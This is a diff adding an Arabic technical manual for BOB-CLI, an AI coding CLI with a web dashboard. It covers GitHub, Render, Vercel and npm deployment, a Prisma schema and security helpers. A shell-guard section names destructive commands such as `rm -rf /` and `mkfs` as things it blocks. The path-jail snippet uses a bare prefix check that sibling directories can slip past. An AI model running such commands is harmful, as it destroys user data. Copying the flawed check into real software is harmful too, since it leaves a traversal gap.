@@ -1,0 +1,6205 @@
+<div dir="rtl" lang="ar">
+
+# 📖 المرجع الهندسي الشامل والتوثيق العملي لمشروع BOB-CLI
+### The Complete Architectural Blueprint, Code Deep-Dive, Git Workflow, and Multi-Platform Deployment Manual
+
+---
+
+## 📑 الفهرس التفصيلي (Table of Contents)
+
+1. [نظرة عامة وفلسفة المشروع (Project Overview & Engineering Philosophy)](#1-نظرة-عامة-وفلسفة-المشروع)
+2. [المعمارية العامة وتدفق البيانات (System Architecture & Data Flow)](#2-المعمارية-العامة-وتدفق-البيانات)
+3. [موقع الكود وكيفية البدء في استخدامه (Where is the Code & How to Start)](#3-موقع-الكود-وكيفية-البدء-في-استخدامه)
+4. [دليل رفع المشروع على GitHub خطوة بخطوة (Pushing to GitHub Master Guide)](#4-دليل-رفع-المشروع-على-github-خطوة-بخطوة)
+5. [إعداد تطبيق GitHub OAuth والمصادقة (GitHub OAuth & Device Flow Setup)](#5-إعداد-تطبيق-github-oauth-والمصادقة)
+6. [نشر السيرفر الخلفي على Render خطوة بخطوة (Deploying Backend to Render)](#6-نشر-السيرفر-الخلفي-على-render-خطوة-بخطوة)
+7. [نشر الفرونت إند على Vercel خطوة بخطوة (Deploying Frontend to Vercel)](#7-نشر-الفرونت-إند-على-vercel-خطوة-بخطوة)
+8. [ربط ومزامنة الروابط النهائية بين المنصات (Cross-Platform Linking & Sync)](#8-ربط-ومزامنة-الروابط-النهائية-بين-المنصات)
+9. [دليل نشر الحزمة على npm والتثبيت العالمي (Publishing to npm Master Guide)](#9-دليل-نشر-الحزمة-على-npm-والتثبيت-العالمي)
+10. [تشريح إعدادات الحزمة والتوزيع (`package.json Deep Dive`)](#10-تشريح-إعدادات-الحزمة-والتوزيع)
+11. [تحليل معماري للكود الأمني والخوارزميات (Security Engineering & Algorithms)](#11-تحليل-معماري-للكود-الأمني-والخوارزميات)
+    * 11.1 [خوارزمية الحماية من SSRF وعزل الشبكات (`ssrf-guard.ts`)](#111-خوارزمية-الحماية-من-ssrf-وعزل-الشبكات)
+    * 11.2 [فاحص الأوامر وحارس التيرمينال (`shell-command-guard.ts`)](#112-فاحص-الأوامر-وحارس-التيرمينال)
+    * 11.3 [حماية المسارات وحبس الملفات (`safe-path.ts`)](#113-حماية-المسارات-وحبس-الملفات)
+12. [نظام قاعدة البيانات ومخطط Prisma (`schema.prisma Breakdown`)](#12-نظام-قاعدة-البيانات-ومخطط-prisma)
+13. [أوضاع التشغيل ومحرك الذكاء الاصطناعي (Plan & Agent Modes)](#13-أوضاع-التشغيل-ومحرك-الذكاء-الاصطناعي)
+14. [دليل وفهرس كل ملف ومجلد في المشروع (Complete File-by-File Catalog)](#14-دليل-وفهرس-كل-ملف-ومجلد-في-المشروع)
+15. [استكشاف الأخطاء وحلولها السريعة (Troubleshooting & FAQs)](#15-استكشاف-الأخطاء-وحلولها-السريعة)
+16. [خارطة إعادة البناء من الصفر (Rebuild Roadmap from Zero)](#16-خارطة-إعادة-البناء-من-الصفر)
+17. [المراحل التفصيلية خطوة بخطوة (Phases 0–11 Step by Step)](#17-المراحل-التفصيلية-خطوة-بخطوة)
+18. [بطاقات الملفات: انسخ أم عدّل أم اكتب من الصفر (Copy / Adapt / Write)](#18-بطاقات-الملفات)
+19. [فهرس أوامر التيرمينال بالترتيب بدون تكرار (Terminal Command Index)](#19-فهرس-أوامر-التيرمينال)
+20. [قوائم التحقق لكل مرحلة (Phase Checklists)](#20-قوائم-التحقق-لكل-مرحلة)
+21. [استكشاف أخطاء إعادة البناء (Rebuild Troubleshooting)](#21-استكشاف-أخطاء-إعادة-البناء)
+22. [البطاقات العملية لكل ملف مع المقتطفات (Practical File Cards)](#22-البطاقات-العملية)
+23. [فهرس الأوامر الكامل بالترتيب (Full Command Index)](#23-فهرس-الأوامر-الكامل)
+24. [دليل إعادة البناء العملي الكامل من الصفر (Full Practical Rebuild)](#24-دليل-إعادة-البناء-العملي)
+25. [التفصيل الموسع لكل مرحلة (Phase Deep Dive)](#25-التفصيل-الموسع)
+26. [التشريح التفصيلي لملفات السيرفر ملفا بملف (Server Deep Dive)](#26-تشريح-السيرفر)
+27. [التشريح التفصيلي للواجهة ملفا بملف (Client Deep Dive)](#27-تشريح-الواجهة)
+28. [فهرس الأوامر المشروح أمرا بأمر (Command Index Explained)](#28-فهرس-الأوامر-المشروح)
+29. [دليل الأمان العملي الشامل (Security Playbook)](#29-دليل-الأمان-العملي)
+30. [دليل النشر التفصيلي خطوة بخطوة (Deployment Playbook)](#30-دليل-النشر-التفصيلي)
+31. [موسوعة أخطاء إعادة البناء والحل (Error Encyclopedia)](#31-موسوعة-الأخطاء)
+32. [بنك الأسئلة والأجوبة الشامل (Q&A Bank)](#32-بنك-الأسئلة)
+33. [الملحق الختامي وخطة العمل (Final Appendix)](#33-الملحق-الختامي)
+34. [قائمة المراجعة النهائية قبل النشر والإصلاحات الحرجة (Final Pre-Publication Review Checklist & Critical Fixes)](#34-قائمة-المراجعة-النهائية-قبل-النشر-والإصلاحات-الحرجة)
+35. [دليل الاختبار الشامل (Testing Guide)](#35-دليل-الاختبار-الشامل)
+36. [مراقبة الأداء والصيانة بعد النشر (Monitoring & Maintenance)](#36-مراقبة-الأداء-والصيانة-بعد-النشر)
+37. [تحسينات الأداء والتوسع (Performance & Scaling)](#37-تحسينات-الأداء-والتوسع)
+38. [دليل CI/CD للنشر التلقائي (CI/CD Pipeline Guide)](#38-دليل-cicd-للنشر-التلقائي)
+39. [استكشاف الأخطاء المتقدمة في النشر (Advanced Deployment Troubleshooting)](#39-استكشاف-الأخطاء-المتقدمة-في-النشر)
+40. [مسرد المصطلحات التقنية (Technical Glossary)](#40-مسرد-المصطلحات-التقنية)
+
+---
+
+## 1. نظرة عامة وفلسفة المشروع
+
+**BOB-CLI** هو بيئة عمل ومساعد برمجي ذكي متكامل يعمل عبر سطر الأوامر (Terminal) مع واجهة ويب حديثة للمصادقة وإدارة الجلسات.
+
+### 💡 المبدأ الهندسي الأساسي (Bring Your Own Key - BYOK):
+تم تصميم النظام بحيث يتم فصل مفاتيح الذكاء الاصطناعي بالكامل عن السيرفر:
+* **السيرفر الخلفي (Backend Server):** مسؤول عن التوثيق (Authentication)، إدارة الجلسات (Sessions)، وتخزين سجل المحادثات والرسائل في قاعدة بيانات PostgreSQL.
+* **جهاز المطور (CLI Client):** ينفذ طلبات الذكاء الاصطناعي مباشرة إلى مزود الخدمة المختار (Google Gemini, OpenAI, Anthropic Claude, أو Ollama المحلي) باستخدام مفتاح API محفوظ ومحمي محلياً على جهاز المستخدم عبر أمر `BOB setup`.
+* **الفوائد الهندسية:**
+  1. **خصوصية مطلقة:** لا يمر كودك أو محادثاتك مع الموديل عبر أي خادم وسيط.
+  2. **صفر تكلفة استضافة للذكاء الاصطناعي:** صاحب السيرفر لا يدفع فواتير استهلاك الـ API للمستخدمين.
+  3. **أقصى سرعة واستجابة:** الاتصال مباشر بين جهاز المطور وخوادم الذكاء الاصطناعي مع دعم التدفق اللحظي (Streaming).
+
+---
+
+## 2. المعمارية العامة وتدفق البيانات
+
+```text
+ ┌────────────────────────────────────────────────────────────────────────┐
+ │                              User Terminal                             │
+ │  ┌──────────────────────────────────────────────────────────────────┐  │
+ │  │                         BOB CLI Tool                             │  │
+ │  │  • CLI Commands (setup, doctor, login, wakeup, history)          │  │
+ │  │  • AI Engine (Vercel AI SDK + Google/OpenAI/Claude/Ollama)       │  │
+ │  │  • Tool Sandbox (Terminal Exec, Safe FS Read/Write, SSRF Guard)  │  │
+ │  └─────────────────┬───────────────────────────────┬────────────────┘  │
+ └────────────────────┼───────────────────────────────┼───────────────────┘
+                      │ (1) Direct AI Calls           │ (2) Auth & Sync
+                      ▼ (User API Key)                ▼ (Bearer Token)
+          ┌───────────────────────┐       ┌───────────────────────────────┐
+          │  AI Cloud / Local     │       │       BOB Backend Server      │
+          │  • Google Gemini API  │       │  • Express.js 5 + TypeScript  │
+          │  • OpenAI API         │       │  • Better-Auth (Device Flow)  │
+          │  • Anthropic API      │       │  • Rate Limiting & SSRF Guard │
+          │  • Local Ollama (GPU) │       └───────────────┬───────────────┘
+          └───────────────────────┘                       │
+                                                          │ Prisma ORM
+                                                          ▼
+                                              ┌───────────────────────┐
+                                              │  Neon PostgreSQL DB   │
+                                              │  • Users & Accounts   │
+                                              │  • Sessions & Tokens  │
+                                              │  • Chat Conversations │
+                                              └───────────────────────┘
+                                                          ▲
+                                                          │
+                                              ┌───────────┴───────────┐
+                                              │   Next.js 16 Web App  │
+                                              │  • Device Approval    │
+                                              │  • Conversation View  │
+                                              │  • Tailwind CSS UI    │
+                                              └───────────────────────┘
+```
+
+---
+
+## 3. موقع الكود وكيفية البدء في استخدامه
+
+### 📍 أين الكود الآن؟
+الكود النظيف والجاهز للإنتاج موجود داخل المسار:
+```text
+d:\New folder (14)\BOB-CLI
+```
+
+### 📂 الهيكل العام للمجلد:
+* `server/`: يحتوي على كود السيرفر الخلفي المبني بـ Express.js وقاعدة البيانات Prisma، بالإضافة إلى كود أداة التيرمينال CLI.
+* `client/`: يحتوي على لوحة تحكم الويب المبنية بأحدث إصدار من Next.js 16 و Tailwind CSS، مع صفحة هبوط تفاعلية تستخدم Three.js في قسم البطل.
+* `.gitignore`: ملف استبعاد الملفات الحساسة والمؤقتة (مثل `.env` ومجلدات `node_modules` و `dist`).
+* `README.md` و `PROJECT_MANUAL.md`: التوثيق ودليل التشغيل.
+
+> **متى تبدأ؟**
+> الآن مباشرة! لا تحتاج إلى تعديل أو نسخ ملفات خارج هذا المجلد. افتح مجلد `BOB-CLI` في محرر الأكواد (VS Code) وابدأ في الخطوة التالية.
+
+---
+
+## 4. دليل رفع المشروع على GitHub خطوة بخطوة
+
+### الخطوة 4.1: إنشاء مستودع جديد على GitHub
+1. ادخل على حسابك في [GitHub](https://github.com).
+2. انقر على أيقونة **`+`** في أعلى اليمين ثم اختر **New repository**.
+3. في خانة **Repository name**، اكتب اسماً معبراً للمشروع (مثل: `bob-ai-cli` أو `bob-cli`).
+4. اختر نوع المستودع **Public** (عام) أو **Private** (خاص).
+5. **تنبيه هام:** لا تضع علامة صح أمام خيارات *Initialize this repository with a README* أو *.gitignore* لأن هذه الملفات مجهزة بالفعل في مشروعك.
+6. انقر على زر **Create repository**.
+7. ستظهر لك صفحة تحتوي على رابط المستودع؛ انسخ الرابط الذي ينتهي بـ `.git` (مثال: `https://github.com/your-username/bob-ai-cli.git`).
+
+---
+
+### الخطوة 4.2: تنفيذ أوامر Git من جهازك
+افتح التيرمينال (PowerShell أو Git Bash أو Terminal الخاص بـ VS Code) في مسار مجلد `BOB-CLI`:
+
+```powershell
+# 1. الانتقال إلى مجلد المشروع
+cd "d:\New folder (14)\BOB-CLI"
+
+# 2. تهيئة مستودع Git محلي داخل المجلد
+git init
+
+# 3. فحص الملفات المكتشفة للتأكد من عدم وجود .env أو node_modules
+git status
+
+# 4. إضافة جميع الملفات إلى الـ Staging Area
+git add .
+
+# 5. تسجيل أول Commit رسمي
+git commit -m "feat: complete initial release of BOB-CLI and Next.js Web Dashboard"
+
+# 6. تسمية الفرع الرئيسي بـ main
+git branch -M main
+
+# 7. ربط المستودع المحلي بمستودع GitHub البعيد (ضع رابط مستودعك بدلاً من الرابط أدناه)
+git remote add origin https://github.com/your-username/bob-ai-cli.git
+
+# 8. رفع الكود إلى GitHub
+git push -u origin main
+```
+
+---
+
+## 5. إعداد تطبيق GitHub OAuth والمصادقة
+
+لكي يعمل نظام تسجيل الدخول من التيرمينال عبر GitHub (Device Flow)، يجب إنشاء تطبيق OAuth App على GitHub:
+
+### الخطوة 5.1: إنشاء التطبيق
+1. ادخل على GitHub وانقر على صورتك الشخصية -> **Settings**.
+2. من القائمة الجانبية في الأسفل، انقر على **Developer settings** -> **OAuth Apps**.
+3. انقر على **New OAuth App** أو **Register a new application**.
+4. املأ البيانات كالتالي:
+   * **Application name:** `BOB CLI Assistant`
+   * **Homepage URL:** ضع رابط الواجهة المبدئي (أثناء التطوير المحلي: `http://localhost:3000`، وعند النشر لاحقاً استبدله برابط Vercel مثل `https://bob-app.vercel.app`).
+   * **Authorization callback URL:** ضع رابط معالجة المصادقة في السيرفر (أثناء التطوير: `http://localhost:3005/api/auth/callback/github`، وعند النشر استبدله برابط Render مثل `https://bob-api.onrender.com/api/auth/callback/github`).
+   * **Enable Device Flow:** ضع علامة صح أمام خيار **Enable Device Flow** (ضروري جداً ليعمل تسجيل الدخول من التيرمينال).
+5. اضغط **Register application**.
+
+---
+
+### الخطوة 5.2: حفظ المفاتيح
+* سيظهر لك **Client ID** (انسخه).
+* اضغط على **Generate a new client secret** وسيظهر لك **Client Secret** (انسخه واحفظه في مكان آمن).
+* هذه المفاتيح هي التي سنضعها في متغيرات البيئة للسيرفر.
+
+---
+
+## 6. نشر السيرفر الخلفي على Render خطوة بخطوة
+
+تم تجهيز ملف `render.yaml` في جذر المستودع كـ Blueprint اختياري. يمكنك نشره تلقائياً من Render أو اتباع الخطوات اليدوية التالية:
+
+### الخطوة 6.1: إنشاء الخدمة على Render
+1. ادخل على [Render Dashboard](https://dashboard.render.com).
+2. انقر على **New +** ثم اختر **Web Service**.
+3. اختر **Build and deploy from a Git repository** ثم اربط حساب GitHub واختر مستودع `bob-ai-cli`.
+4. اضبط الإعدادات التالية بدقة:
+
+| الإعداد (Field) | القيمة المطلوبة (Value) | الشرح |
+| :--- | :--- | :--- |
+| **Name** | `bob-api` | اسم خدمة السيرفر على Render |
+| **Region** | `Frankfurt (EU Central)` | اختر المنطقة الأقرب لمستخدميك |
+| **Root Directory** | `server` | يخبر Render أن كود السيرفر موجود داخل مجلد server |
+| **Runtime** | `Node` | بيئة تشغيل نود |
+| **Build Command** | `npm install` | يثبت الحزم ويشغّل prepare (بناء dist) وpostinstall (توليد Prisma) |
+| **Start Command** | `npm start` | يشغّل `node dist/index.js` بعد اكتمال البناء |
+
+> ⚠️ لا تضع `prisma db push` في Start Command؛ فهو يعدّل قاعدة الإنتاج في كل إعادة تشغيل. طبّق الترحيلات يدويًا قبل النشر: `npx prisma migrate deploy`.
+
+---
+
+### الخطوة 6.2: إدخال المتغيرات البيئية (Environment Variables)
+انزل إلى قسم **Environment Variables** وأضف المتغيرات التالية:
+
+```env
+DATABASE_URL=postgresql://user:password@host/dbname?sslmode=verify-full&channel_binding=require
+BETTER_AUTH_URL=https://bob-api.onrender.com
+BETTER_AUTH_SECRET=a-super-secret-random-key-with-at-least-32-characters
+GITHUB_CLIENT_ID=your_github_client_id_from_step_5
+GITHUB_CLIENT_SECRET=your_github_client_secret_from_step_5
+CLIENT_APP_URL=https://bob-app.vercel.app
+NODE_ENV=production
+# اختياري لمعاينات Vercel أو النطاقات الفرعية:
+# EXTRA_TRUSTED_ORIGINS=https://preview.vercel.app
+# ALLOWED_ORIGINS=https://preview.vercel.app
+```
+
+> `PORT` يضبطه Render تلقائياً؛ لا تضفه إلى القائمة. لا تضع مفاتيح AI هنا؛ تبقى في إعدادات CLI المحلية.
+
+5. اضغط **Create Web Service**.
+6. سيبدأ Render في سحب الكود وبناء السيرفر، وخلال دقيقتين ستصبح الخدمة نشطة وتمنحك رابطاً عاماً مثل: `https://bob-api.onrender.com`.
+
+---
+
+## 7. نشر الفرونت إند على Vercel خطوة بخطوة
+
+1. ادخل على [Vercel Dashboard](https://vercel.com).
+2. انقر على **Add New...** ثم اختر **Project**.
+3. اختر مستودع `bob-ai-cli` من قائمة مستودعات GitHub واضغط **Import**.
+4. في شاشة الإعداد:
+   * في خانة **Root Directory**، انقر على **Edit** وحدد مجلد: `client`.
+   * في خانة **Framework Preset**، سيتعرف Vercel تلقائياً على `Next.js`.
+5. في قسم **Environment Variables**، أضف المتغيرات:
+   ```env
+   NEXT_PUBLIC_APP_URL=https://bob-app.vercel.app
+   NEXT_PUBLIC_AUTH_SERVER_URL=https://bob-api.onrender.com
+   ```
+6. اضغط على زر **Deploy**.
+7. بعد دقيقة واحدة، سيكتمل النشر ويمنحك Vercel رابط الموقع (مثال: `https://bob-app.vercel.app`).
+
+---
+
+## 8. ربط ومزامنة الروابط النهائية بين المنصات
+
+بعد أن أصبح لديك رابط السيرفر على Render ورابط الويب على Vercel، نقوم بالربط النهائي في 3 أماكن:
+
+1. **في لوحة تحكم Render:**
+   * ادخل على `bob-api` -> **Environment**.
+   * تأكد من أن قيمة `CLIENT_APP_URL` تساوي رابط Vercel الفعلي (مثل `https://bob-app.vercel.app`).
+   * تأكد من أن قيمة `BETTER_AUTH_URL` تساوي رابط Render الفعلي (مثل `https://bob-api.onrender.com`).
+   * احفظ التغييرات بالضغط على **Save Changes**.
+
+2. **في إعدادات GitHub OAuth App:**
+   * ادخل على إعدادات تطبيقك على GitHub.
+   * حدّث **Homepage URL** ليصبح رابط Vercel (`https://bob-app.vercel.app`).
+   * حدّث **Authorization callback URL** ليصبح:
+     `https://bob-api.onrender.com/api/auth/callback/github`
+   * اضغط **Update application**.
+
+---
+
+## 9. دليل نشر الحزمة على npm والتثبيت العالمي
+
+لنشر أداة الـ CLI على مستودع حزم **npm** الرسمي ليتمكن أي مستخدم في العالم من تنزيلها بأمر:
+```bash
+npm install -g bob-ai-cli
+```
+
+### 🚀 خطوات النشر بالتفصيل:
+
+#### الخطوة 9.1: تسجيل الدخول إلى npm
+إذا لم يكن لديك حساب على npm، أنشئ حساباً مجانياً على [npmjs.com](https://www.npmjs.com). ثم افتح التيرمينال داخل مجلد `server/`:
+
+```powershell
+cd "d:\New folder (14)\BOB-CLI\server"
+npm login
+```
+*(سيطلب منك اسم المستخدم وكلمة المرور ورمز التحقق الثنائي OTP عبر البريد أو تطبيق المصادقة).*
+
+---
+
+#### الخطوة 9.2: فحص البناء والأمان محلياً
+تأكد من أن الكود يتم بناؤه بنجاح وبدون أخطاء:
+```powershell
+npm run typecheck
+npm run build
+```
+
+---
+
+#### الخطوة 9.3: نشر الحزمة
+```powershell
+npm publish --access public
+```
+
+---
+
+### 🔄 كيفية تحديث الحزمة مستقبلاً على npm:
+عندما تقوم بعمل تعديلات برمجية جديدة على الـ CLI وتريد إصدار تحديث للمستخدمين:
+```powershell
+# 1. زيادة رقم الإصدار تلقائياً (Patch version e.g. 1.0.0 -> 1.0.1)
+npm version patch
+
+# 2. إعادة النشر
+npm publish --access public
+```
+
+---
+
+### 💻 تجربة المستخدم النهائي بعد النشر:
+أي شخص على أنظمة Windows أو macOS أو Linux ينفذ التالي:
+
+```bash
+# 1. تثبيت الأداة عالمياً
+npm install -g bob-ai-cli
+
+# 2. إعداد مفتاح ومزود الذكاء الاصطناعي (Gemini / OpenAI / Claude / Ollama)
+BOB setup
+
+# 3. فحص الاتصال والجلسة
+BOB doctor
+
+# 4. تسجيل الدخول بجهازه
+BOB login
+
+# 5. تشغيل المساعد والبدء في البرمجة
+BOB up
+```
+
+---
+
+## 10. تشريح إعدادات الحزمة والتوزيع
+
+ملف `server/package.json` هو عصب المشروع للتوزيع والتشغيل:
+
+```json
+{
+  "name": "bob-ai-cli",
+  "version": "1.0.0",
+  "description": "Terminal AI coding assistant with device-flow login — Plan Mode and Agent Mode app generation, powered by Gemini, OpenAI, Anthropic or a local Ollama model. This package also ships the BOB API server.",
+  "main": "dist/index.js",
+  "bin": {
+    "BOB": "./dist/cli/main.js",
+    "bob": "./dist/cli/main.js"
+  },
+  "files": [
+    "dist",
+    "prisma",
+    "prisma.config.ts",
+    "scripts",
+    ".env.example"
+  ],
+  "engines": {
+    "node": ">=20.11"
+  },
+  "scripts": {
+    "test": "npm run typecheck",
+    "dev": "nodemon --exec tsx src/index.ts",
+    "build": "tsc -p tsconfig.build.json",
+    "typecheck": "tsc --noEmit && tsc -p tsconfig.scripts.json",
+    "start": "node dist/index.js",
+    "start:tsx": "tsx src/index.ts",
+    "postinstall": "node scripts/postinstall.mjs",
+    "prepare": "node scripts/prepare.mjs",
+    "prepublishOnly": "npm run typecheck && npm run build"
+  }
+}
+```
+
+### 🔍 تحليل العناصر البرمجية:
+1. **`bin`:** يحتوي على رابطين (`BOB` و `bob`) يشيران إلى `dist/cli/main.js`. يحتوي الملف في أول سطر على:
+   ```javascript
+   #!/usr/bin/env node
+   ```
+   وهذا يخبر نظام التشغيل بتنفيذ الملف عبر محرك Node.js مباشرة كأمر نظام عالمي.
+2. **`files`:** قائمة الملفات التي يرفعها `npm publish` إلى خوادم npm، وهي النسخة المجمعة `dist` وملفات Prisma، مع حجب الكود الخام `src/` لتقليل الحجم وتسريع التثبيت.
+3. **`prepublishOnly`:** أمان تلقائي يقوم بتشغيل `typecheck` و `build` قبل أي رفع لضمان عدم رفع كود معطوب إطلاقاً.
+
+---
+
+## 11. تحليل معماري للكود الأمني والخوارزميات
+
+---
+
+### 11.1 خوارزمية الحماية من SSRF وعزل الشبكات (`ssrf-guard.ts`)
+
+تمنع الخوارزمية محاولات توجيه الذكاء الاصطناعي لقراءة عناوين محلية أو خوادم سحابية سرية:
+
+```typescript
+function isPrivateIpv4(address: string): boolean {
+  const parts = address.split(".").map(Number);
+  if (parts.length !== 4 || parts.some((p) => !Number.isInteger(p) || p < 0 || p > 255)) {
+    return true; // عناوين غير سليمة → تُعامل كخطر
+  }
+  const [a, b] = parts as [number, number, number, number];
+
+  if (a === 0 || a === 10 || a === 127) return true; // شبكات محلية و Loopback
+  if (a === 100 && b >= 64 && b <= 127) return true; // Carrier-Grade NAT
+  if (a === 169 && b === 254) return true; // Link-Local وخوادم AWS Metadata
+  if (a === 172 && b >= 16 && b <= 31) return true; // RFC 1918 Class B Private
+  if (a === 192 && b === 168) return true; // RFC 1918 Class C Private
+  if (a === 192 && b === 0) return true; // IETF Protocol Assignments
+  if (a === 198 && (b === 18 || b === 19)) return true; // Benchmarking
+  if (a >= 224) return true; // Multicast و Broadcast
+  return false;
+}
+```
+
+* **نطاق `169.254.169.254`:** أهم نقطة أمان في التطبيقات السحابية لحماية الـ AWS IAM Instance Credentials من الاختراق.
+* **نطاقات `127.0.0.1` و `192.168.x.x` و `10.x.x.x`:** تمنع الوصول للخدمات الداخلية في شبكة المطور.
+
+---
+
+### 11.2 فاحص الأوامر وحارس التيرمينال (`shell-command-guard.ts`)
+
+* **كشف الأوامر التدميرية:** فحص شجرة الأوامر لمنع مسح الملفات الجذرية (`rm -rf /`) أو أوامر تهيئة الأقراص (`mkfs`).
+* **عزل المتغيرات الحساسة (`SECRET_ENV_PATTERN`):** إخفاء متغيرات البيئة التي تحتوي على مفاتيح وتوكنات سرية عن العمليات الفرعية (Child Processes).
+* **بوابة الموافقة البشرية (Human-in-the-Loop):** لا يتم تنفيذ أي أمر تيرمينال إلا بعد موافقة صريحة من المستخدم بالضغط على تأكيد.
+
+---
+
+### 11.3 حماية المسارات وحبس الملفات (`safe-path.ts`)
+
+تستخدم دوال `resolveJailedPath` فحص المسار الحقيقي المقارن بمسار مجلد العمل:
+```typescript
+const realWorkDir = await fs.realpath(workDir);
+const targetPath = path.resolve(realWorkDir, userSuppliedPath);
+if (!targetPath.startsWith(realWorkDir)) {
+  throw new Error("Access Denied: Path traversal detected!");
+}
+```
+هذا يمنع استغلال الروابط النسبية `../../` للوصول لملفات النظام الحساسة.
+
+---
+
+## 12. نظام قاعدة البيانات ومخطط Prisma
+
+ملف `server/prisma/schema.prisma` يعتمد على PostgreSQL:
+
+```prisma
+datasource db {
+  provider = "postgresql"
+}
+
+generator client {
+  provider = "prisma-client-js"
+}
+
+model User {
+  id            String         @id
+  name          String
+  email         String         @unique
+  emailVerified Boolean        @default(false)
+  image         String?
+  createdAt     DateTime       @default(now())
+  updatedAt     DateTime       @default(now()) @updatedAt
+  sessions      Session[]
+  accounts      Account[]
+  conversation  Conversation[]
+
+  @@map("user")
+}
+
+model Session {
+  id        String   @id
+  expiresAt DateTime
+  token     String   @unique
+  createdAt DateTime @default(now())
+  updatedAt DateTime @updatedAt
+  ipAddress String?
+  userAgent String?
+  userId    String
+  user      User     @relation(fields: [userId], references: [id], onDelete: Cascade)
+
+  @@index([userId])
+  @@map("session")
+}
+
+model Account {
+  id                    String    @id
+  accountId             String
+  providerId            String
+  userId                String
+  user                  User      @relation(fields: [userId], references: [id], onDelete: Cascade)
+  accessToken           String?
+  refreshToken          String?
+  createdAt             DateTime  @default(now())
+  updatedAt             DateTime  @updatedAt
+
+  @@index([userId])
+  @@map("account")
+}
+
+model DeviceCode {
+  id              String    @id
+  deviceCode      String    @unique(map: "deviceCode_deviceCode_uidx")
+  userCode        String    @unique(map: "deviceCode_userCode_uidx")
+  userId          String?
+  expiresAt       DateTime
+  status          String
+  lastPolledAt    DateTime?
+  pollingInterval Int?
+
+  @@map("deviceCode")
+}
+
+model Conversation {
+  id        String    @id @default(cuid())
+  userId    String
+  title     String?
+  mode      String    @default("plan")
+  createdAt DateTime  @default(now())
+  updatedAt DateTime  @updatedAt
+
+  user      User      @relation(fields: [userId], references: [id], onDelete: Cascade)
+  messages  Message[]
+
+  @@map("conversation")
+}
+
+model Message {
+  id             String       @id @default(cuid())
+  conversationId String
+  role           String       // user, assistant, system, tool
+  content        String
+  createdAt      DateTime     @default(now())
+  conversation   Conversation @relation(fields: [conversationId], references: [id], onDelete: Cascade)
+
+  @@index([conversationId])
+  @@map("message")
+}
+```
+
+---
+
+## 13. أوضاع التشغيل ومحرك الذكاء الاصطناعي
+
+### 📋 1. وضع التخطيط والأدوات (`Plan Mode`):
+* يتم اختياره من القائمة أو عبر أمر `/plan`.
+* يتيح للمطور تحديد أدوات محددة للجلسة:
+  * `Web Search`: بحث حي وجلب أحدث التوثيقات البرمجية.
+  * `Terminal`: تنفيذ أوامر النظام مع تأكيد مسبق.
+  * `File System`: قراءة وكتابة وتعديل ملفات المشروع.
+  * `Download File`: تحميل حزم وملفات خارجية.
+  * `Code Execution`: تشغيل جافاسكريبت معزول.
+
+### 🤖 2. وضع الوكيل المستقل (`Agent Mode`):
+* يتم اختياره من القائمة أو عبر أمر `/agent`.
+* يقوم المطور بوصف التطبيق المطلوب بالكامل، ويقوم الوكيل ببناء المشروع كاملاً بكافة ملفاته وهيكله وأوامر تشغيله ذاتياً.
+
+### 🔄 3. مقاومة الأعطال (Failover Models):
+* عند حدوث ضغط على نموذج معين (مثل `gemini-3.6-flash` بخطأ 503)، ينتقل المحرك تلقائياً إلى النموذج الاحتياطي المستقر (`gemini-flash-latest`) لضمان استمرار الجلسة دون انقطاع.
+
+---
+
+## 14. دليل وفهرس كل ملف ومجلد في المشروع
+
+| المسار | الوظيفة والدور |
+| :--- | :--- |
+| `server/src/index.ts` | نقطة انطلاق خادم Express الخلفي |
+| `server/src/app.ts` | إعداد تطبيق Express والوسائط والحماية |
+| `server/src/cli/main.ts` | المدخل الرئيسي لتنفيذ أوامر BOB في التيرمينال |
+| `server/src/cli/chat/chat-with-plan.ts` | محرك تشغيل وضع Plan Mode |
+| `server/src/cli/chat/chat-with-ai-agent.ts` | محرك تشغيل وضع Agent Mode |
+| `server/src/cli/commands/ai/setup.ts` | أمر إعداد مزود الذكاء الاصطناعي ومفتاح الـ API |
+| `server/src/cli/commands/ai/doctor.ts` | أمر فحص سلامة النظام والاتصال |
+| `server/src/cli/commands/ai/history.ts` | أمر استعراض واستئناف المحادثات |
+| `server/src/cli/commands/ai/wakeUp.ts` | أمر بدء جلسة التفاعل واختيار الوضع |
+| `server/src/cli/commands/auth/login.ts` | أوامر تسجيل الدخول والخروج والتحقق من الهوية |
+| `server/src/lib/auth.ts` | إعداد مكتبة Better-Auth وتطبيق GitHub OAuth |
+| `server/src/lib/db.ts` | عميل Prisma Client المشترك |
+| `server/src/lib/env.ts` | فاحص متغيرات البيئة الصارم |
+| `server/src/lib/ssrf-guard.ts` | حارس الشبكات من هجمات SSRF |
+| `server/src/lib/shell-command-guard.ts` | فاحص أمان أوامر التيرمينال |
+| `server/src/lib/safe-path.ts` | حارس مسارات الملفات من Path Traversal |
+| `client/app/page.tsx` | الصفحة الرئيسية للموقع التعريفي بـ BOB |
+| `client/app/globals.css` | متغيرات السمة، تدرّجات العلامة، وتأثيرات الهيرو والأمان |
+| `client/components/three-hero.tsx` | خلفية Three.js تفاعلية لقسم البطل مع تنظيف كامل للموارد |
+| `client/components/hero-preview.tsx` | معاينة منتج ثابتة تعرض محادثة Plan Mode |
+| `client/components/mode-showcase.tsx` | تبويبات Plan/Agent/Chat التفاعلية مع معاينات طرفية |
+| `client/components/landing/` | أقسام الصفحة الرئيسية المقسّمة (Hero, Modes, Features, Providers, Security, Install, Commands, CTA) مع بياناتها المشتركة في `landing-data.ts` |
+| `client/components/conversation-detail-ui.tsx` | فقاعات الرسائل وشريط أدوات صفحة تفاصيل المحادثة |
+| `client/components/conversations-empty.tsx` | حالات الفراغ والخطأ لقائمة المحادثات |
+| `client/components/use-delete-conversation.tsx` | hook موحّد لمنطق حذف المحادثة ونافذة التأكيد |
+| `client/components/login-form.tsx` | نموذج تسجيل الدخول عبر GitHub OAuth |
+| `client/components/approve-content.tsx` | منطق صفحة موافقة الجهاز على طلب التفويض |
+| `client/components/reveal.tsx` | مكوّن الظهور التدريجي عند التمرير مع توافق SSR |
+| `client/components/theme-provider.tsx` و`theme-toggle.tsx` | مزوّد السمة الفاتحة/الداكنة وزر التبديل |
+| `client/components/install-command.tsx` | عرض أمر التثبيت مع نسخ للحافظة |
+| `client/hooks/use-mobile.ts` | كشف حجم الشاشة عبر `useSyncExternalStore` |
+| `client/public/icons/` | شعارات مزوّدي النماذج (OpenAI, Claude, Gemini, Ollama) |
+| `client/app/dashboard/` | لوحة تحكم استعراض سجل المحادثات والرسائل |
+| `client/app/approve/` | صفحة موافقة المستخدم على كود الجهاز |
+| `client/lib/auth-client.ts` | عميل مصادقة Better-Auth في المتصفح |
